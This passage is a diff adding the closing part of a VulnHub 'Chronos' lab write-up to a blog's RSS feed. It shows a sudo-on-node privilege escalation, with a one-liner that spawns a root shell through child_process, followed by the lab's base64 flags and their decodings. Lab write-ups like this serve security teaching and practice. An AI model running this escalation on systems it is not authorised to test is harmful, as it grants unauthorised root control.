+</span></span></code></pre></div><p>Since <code>node</code> can execute arbitrary JavaScript code, this effectively allows arbitrary command execution as the root user.</p>
+<p>A root shell can be spawned directly using Node&rsquo;s <code>child_process</code> module:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/node -e <span style="color:#e6db74">&#39;require(&#34;child_process&#34;).spawn(&#34;/bin/sh&#34;,{stdio:[0,1,2]})&#39;</span>
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/vulnhub/chronos/sudo_perm_imera.png"></p>
+<p>Executing the command immediately spawned a root shell, completing the privilege escalation.</p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>byBjaHJvbm9zIHBlcm5hZWkgZmlsZSBtb3UK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>o chronos pernaei file mou
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>YXBvcHNlIHNpb3BpIG1hemV1b3VtZSBvbmVpcmEK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>apopse siopi mazeuoume oneira
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
